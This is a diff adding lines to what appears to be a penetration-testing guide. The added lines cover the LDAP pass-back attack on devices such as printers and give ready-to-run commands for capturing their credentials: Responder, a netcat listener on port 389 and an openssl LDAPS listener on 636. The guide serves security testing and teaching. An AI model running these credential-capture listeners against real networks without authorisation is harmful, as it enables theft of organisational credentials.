@@ -412,6 +412,26 @@ If the authentication method is too secure, the credentials will not be transmit
 
 This [LDAP server container](https://github.com/pedrojosenavasperez/ldap-passback-docker) is configured to support plaintext authentication, easing to perform a LDAP Pass-back attack.
 
+Alternatively, use `Responder` with the LDAP protocol enabled in its configuration file:
+
+```shell
+sudo responder -I eth1 [-A|--analyze]
+```
+
+- `[-A|--analyze]` - Analyze mode. See requests without poisoning
+
+Use `netcat` to setup a LDAP listener on port `389`:
+
+```shell
+sudo nc -lvnp 389 | xxd
+```
+
+Use `openssl` to setup a LDAPS listener on port `636`:
+
+```shell
+openssl req -x509 -newkey rsa:2048 -nodes -keyout k.pem -out c.pem -subj /CN=x -days 1 && sudo openssl s_server -accept 636 -cert c.pem -key k.pem -quiet | xxd
+```
+
 ## PXE Boot Image Retrieval
 
 **Microsoft Deployment Toolkit (MDT)** is a Microsoft service that assists with automating the deployment of Microsoft Operating Systems (OS) to the organization machines. Essentially it allows the IT team to pre-configure and manage boot images.
